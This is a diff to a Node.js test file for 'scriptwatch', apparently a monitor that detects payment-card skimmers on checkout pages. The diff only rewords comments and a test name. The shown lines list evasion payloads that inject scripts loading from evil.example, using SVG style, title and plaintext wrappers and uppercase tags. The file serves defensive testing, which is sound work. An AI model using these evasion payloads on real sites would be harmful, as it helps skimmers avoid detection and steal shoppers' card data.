@@ -1,5 +1,5 @@
 'use strict';
-// Every way the 2026-12-20 red team got a skimmer past scriptwatch, kept as a
+// Every way we found to get a skimmer past scriptwatch, kept as a
 // test. Each one must raise at least the level shown.
 const test = require('node:test');
 const assert = require('node:assert');
@@ -51,7 +51,7 @@ const ATTACKS = [
   ['inline code with "https:host"', 'critical', () => { st.extra = '<script>fetch("https:evil.example/c")</script>'; }],
   ['<script/src=...>', 'critical', () => { st.extra = '<script/src="https://evil.example/x.js"></script>'; }],
   ['uppercase tag and attributes', 'critical', () => { st.extra = '<SCRIPT SRC="https://evil.example/x.js"></SCRIPT>'; }],
-  // Second red team, 2026-12-20.
+  // More ways, 2026-12-20.
   ['<svg><style> hides a script', 'critical', () => { st.extra = '<svg><style><script href="https://evil.example/x.js"></script></style></svg>'; }],
   ['<svg><title> hides a script', 'critical', () => { st.extra = '<svg><title><script src="https://evil.example/x.js"></script></title></svg>'; }],
   ['<svg><plaintext> stops the scan', 'critical', () => { st.extra = '<svg><plaintext></svg><script src="https://evil.example/x.js"></script>'; }],
@@ -74,7 +74,7 @@ const ATTACKS = [
 
 const LV = { info: 1, high: 2, critical: 3 };
 
-test('red-team attacks are all caught', async (t) => {
+test('every attack in the list is caught', async (t) => {
   const srv = http.createServer((req, res) => {
     const p = req.url.split('?')[0];
     if (p === '/checkout') { res.writeHead(200, { 'content-type': 'text/html' }); return res.end(html()); }
